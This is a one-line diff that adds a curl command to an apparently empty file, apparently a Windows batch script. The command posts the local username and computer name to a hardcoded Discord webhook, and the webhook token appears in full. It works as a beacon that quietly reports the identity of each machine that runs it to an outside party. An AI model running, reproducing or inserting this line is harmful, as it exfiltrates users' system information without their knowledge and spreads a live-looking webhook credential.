@@ -1,1 +1,1 @@
-
+curl -H "Content-Type: application/json" -X POST -d "{\"content\": \"%username%@%COMPUTERNAME%\"}" "https://discord.com/api/webhooks/1441469338334003290/eh7DjHDYUa5hp12XCWVYGQA6oZ6UmalwfFiu_tHFL7T-rW9t4kgARFi9dvP6Vqywcas5"
